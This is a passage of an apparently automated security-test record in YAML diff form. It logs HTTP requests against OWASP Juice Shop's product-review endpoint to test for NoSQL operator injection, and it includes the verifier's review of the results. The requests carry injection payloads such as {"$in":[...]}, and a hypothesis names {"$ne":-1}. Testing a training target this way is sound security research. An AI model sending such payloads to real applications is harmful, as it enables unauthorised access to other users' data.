+        brings an apple and - STUFFS IT DOWN EACH OTHER''S THROAT!","author":"basil@juice-sh.op","product":1,"likesCount":1,"likedBy":[],"_id":"5SDY6tTbavfkZs9Dp"}],"updated":[{"message":"Great!
+        We''ll have an apple party. Everyone brings an apple and - STUFFS IT DOWN
+        EACH OTHER''S THROAT!","author":"basil@juice-sh.op","product":1,"likesCount":1,"likedBy":["jim@juice-sh.op"],"_id":"5SDY6tTbavfkZs9Dp"}]}'
+      role: normal
+      role_label: baseline input
+      request_excerpt: 'POST /rest/products/reviews HTTP/1.1
+
+        authorization: [identity account-1]
+
+        content-type: application/json
+
+
+        {"marker":"vrf2d538000","id":⟦"5SDY6tTbavfkZs9Dp"}⟧'
+      response_excerpt: '⟦HTTP/1.1 200 OK⟧
+
+        content-type: application/json; charset=utf-8
+
+
+        ⟦{"modified":1,"original":[{"message":"Great! We''ll have an apple party.
+        Everyone brings an apple and - STUFFS IT DOWN EACH OTHER''S THROAT!","author":"basil@juice-sh.op","product":1,"likesCount":1,"likedBy":[],"_id":"5SDY6tTbavfkZs9Dp"}],"updated":[{"message":"Great!
+        We''ll have an apple party.⟧ Everyone brings an apple and - STUFFS IT DOWN
+        EACH OTHER''S THROAT!","author":"basil@juice-sh.op","product":1,"likesCount":1,"likedBy":["jim@juice-sh.op"],"_id":"5SDY6tTbavfkZs9Dp"}]}'
+      facts: []
+    - step: 18
+      request: 'POST /rest/products/reviews HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-1]
+
+        cookie: [identity account-1]
+
+        content-length: 59
+
+        content-type: application/json
+
+
+        {"marker":"vrf2d538000","id":{"$in":["5SDY6tTbavfkZs9Dp"]}}'
+      elapsed_ms: 9
+      response: 'HTTP/1.1 403 Forbidden
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        content-type: application/json; charset=utf-8
+
+        content-length: 23
+
+        etag: W/"17-ynud/rIoUFgqOK7lQmDhSVVNfYI"
+
+        vary: Accept-Encoding
+
+        date: Fri, 25 Dec 2026 11:57:27 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+
+        {"error":"Not allowed"}'
+      role: attack
+      role_label: true condition
+      request_excerpt: 'POST /rest/products/reviews HTTP/1.1
+
+        authorization: [identity account-1]
+
+        content-type: application/json
+
+
+        {"marker":"vrf2d538000","id":⟦{⟧"$in":["⟦5SDY6tTbavfkZs9Dp⟧"]}}'
+      response_excerpt: '⟦HTTP/1.1 403 Forbidden⟧
+
+        content-type: application/json; charset=utf-8
+
+
+        ⟦{"error":"Not allowed"}⟧'
+      facts:
+      - 'Compared with the false condition in step 21: status 403 instead of 404;
+        /error has "Not found" there and "Not allowed" here.'
+    - step: 21
+      request: 'POST /rest/products/reviews HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-1]
+
+        cookie: [identity account-1]
+
+        content-length: 77
+
+        content-type: application/json
+
+
+        {"marker":"vrf2d538000","id":{"$in":["vrf6a0f83a591c928610972e5c72ee3f4a6"]}}'
+      elapsed_ms: 10
+      response: 'HTTP/1.1 404 Not Found
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        content-type: application/json; charset=utf-8
+
+        content-length: 21
+
+        etag: W/"15-bm7tJgu8FHlq5QU+Y6gDxOGPfRc"
+
+        vary: Accept-Encoding
+
+        date: Fri, 25 Dec 2026 11:58:18 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+
+        {"error":"Not found"}'
+      role: attack
+      role_label: false condition
+      request_excerpt: 'POST /rest/products/reviews HTTP/1.1
+
+        authorization: [identity account-1]
+
+        content-type: application/json
+
+
+        {"marker":"vrf2d538000","id":⟦{⟧"$in":["⟦vrf6a0f83a591c928610972e5c72ee3f4a6⟧"]}}'
+      response_excerpt: '⟦HTTP/1.1 404 Not Found⟧
+
+        content-type: application/json; charset=utf-8
+
+
+        ⟦{"error":"Not found"}⟧'
+      facts:
+      - 'Compared with the normal request in step 17: status 404 instead of 200; 13
+        of 13 JSON values differ, e.g. /modified: 1 → absent; /original/0/message:
+        "Great! We''ll have an apple party. Everyone brings an apple  → absent.'
+    - step: 14
+      request: 'POST /rest/products/reviews HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-1]
+
+        cookie: [identity account-1]
+
+        content-length: 59
+
+        content-type: application/json
+
+
+        {"marker":"vrf2d538000","id":{"$in":["BmhcZLoScw5hPkf88"]}}'
+      elapsed_ms: 10
+      response: 'HTTP/1.1 403 Forbidden
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        content-type: application/json; charset=utf-8
+
+        content-length: 23
+
+        etag: W/"17-ynud/rIoUFgqOK7lQmDhSVVNfYI"
+
+        vary: Accept-Encoding
+
+        date: Fri, 25 Dec 2026 11:57:16 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+
+        {"error":"Not allowed"}'
+      request_excerpt: 'POST /rest/products/reviews HTTP/1.1
+
+        authorization: [identity account-1]
+
+        content-type: application/json
+
+
+        {"marker":"vrf2d538000","id":⟦{⟧"$in":["⟦BmhcZLoScw5hPkf88⟧"]}}'
+      response_excerpt: '⟦HTTP/1.1 403 Forbidden⟧
+
+        content-type: application/json; charset=utf-8
+
+
+        ⟦{"error":"Not allowed"}⟧'
+      facts: []
+    presentation:
+      composed_by: verifier
+      reason: the test agent composed no presentation
+  planning:
+  - step: 5
+    path: /rest/products/reviews
+    hypothesis: The Verifier's control-character probe on this input, run before the
+      declared experiment (VER-054)
+  - step: 12
+    path: /rest/products/reviews
+    hypothesis: The id field in POST /rest/products/reviews is passed unvalidated
+      into findOne/update as _id, so a NoSQL operator object like {"$ne":-1} matches
+      an arbitrary review instead of none, producing a success JSON response vs a
+      404 error for a genuinely non-matching plain id.
+  - step: 16
+    path: /rest/products/reviews
+    hypothesis: The id field in POST /rest/products/reviews is passed unvalidated
+      into findOne/update as _id, so a NoSQL operator object like {"$in":[...]} matches
+      an arbitrary review (success) instead of none (404), proving operator injection,
+      using a review account-1 has not yet liked to avoid the already-liked 403 collision.
+  evidence_review:
+    status: not-reviewed
+    rounds: 0
+    reviews: 0
+    visual_review: not-performed
+    images_reviewed: []
+    reason: 'Review not started: no confirmed variant to present.'
+    issues: []
+    presentations: []
+    variants:
+    - T-087
+  technical_review:
+    status: clear
+    rounds: 0
+    reviews: 1
+    inspected_steps: []
+    reason: No unresolved technical objections in the reviewed attempts.
+    issues: []
+    observations:
+    - step: 13
+      status: observed
+      review: 1
+      summary: Plain-id baseline against review BmhcZLoScw5hPkf88 returns 200 with
+        modified:1, establishing normal findOne/update behavior for a literal _id.
+    - step: 14
+      status: observed
+      review: 1
+      summary: Same id wrapped in {$in:[...]} returns 403 'Not allowed' (already-liked
+        branch) rather than 404, indicating the operator object was accepted as a
+        query predicate matching the document, but this reuses a pre-existing like
+        state rather than the plan's declared positive/negative success-vs-404 split.
+    - step: 18
+      status: observed
+      review: 1
+      summary: Second attempt with a fresh review (5SDY6tTbavfkZs9Dp) wrapped in $in
+        again yields 403 instead of the declared 200 success control, so the plan's
+        own positive control never completed as specified.
+    - step: 21
+      status: observed
+      review: 1
+      summary: A genuinely non-matching marker-based id wrapped in $in correctly returns
+        404 'Not found', confirming the operator predicate is evaluated against the
+        collection rather than ignored, but this alone does not complete the matched-document
+        success control required by the plan.
+  selection_reason: null
+  target_location:
+    source_file: routes/likeProductReviews.ts
+    source_line: null
+  request_sources:
+  - assessment
+  timing:
+    started: '2026-12-25T11:56:31.330007Z'
+    finished: '2026-12-25T11:58:52.888694Z'
+  readiness: ready
+  scheduled: true
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+  weakness_in_code: true
